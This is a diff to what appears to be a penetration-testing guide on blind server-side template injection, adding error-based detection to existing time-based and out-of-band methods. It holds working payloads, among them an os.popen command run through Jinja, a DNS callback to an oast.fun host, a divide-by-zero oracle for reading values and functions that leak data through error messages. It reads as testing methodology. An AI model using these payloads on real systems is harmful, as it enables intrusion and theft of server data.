@@ -70,6 +70,10 @@ When output isn't reflected:
 
 - **Time-based**: payload that triggers a sleep on the host language (`{{cycler.__init__.__globals__.os.popen('sleep 5').read()}}` for Jinja, `${T(java.lang.Thread).sleep(5000)}` for SpEL, `<%= sleep(5) %>` for ERB)
 - **OAST**: payload that performs a DNS lookup or HTTP fetch to attacker infrastructure (`{{request.application.__globals__.__builtins__.__import__('socket').gethostbyname('x.<id>.oast.fun')}}`)
+- **Through errors**, when nothing is printed but a failure looks different from a success. Send each pair three times, in mixed order; a WAF or a strict field also gives errors, so one pair proves nothing:
+  - is it evaluated at all? `(3*4/2)` works and `3*)2(/4` fails, inside the engine's own delimiters (`{{ }}`, `${ }`, `<%= %>`);
+  - yes/no answers: `1/(CONDITION)` fails only when the condition is false. Python: `{{1/('a'.join('bc')=='bac')}}` is fine, `=='abc'` divides by zero. That reads any value one comparison at a time;
+  - verbose errors print the value themselves: Python `getattr("", VALUE)`, PHP `call_user_func(VALUE)`, Ruby `File.read(VALUE)`, Node `require(VALUE)`, Elixir `[1, 2][VALUE]`, Freemarker `${VALUE?new()}`, Velocity `#include(VALUE)`. Put a marker such as `Y:/A:/` in front of the value. (After V. Korchagin, "Successful Errors", first in PortSwigger's top 10 of 2025.)
 - **Length / ETag diff**: payload whose evaluation changes the body length, even if the value isn't directly visible
 
 ## Key Vulnerabilities
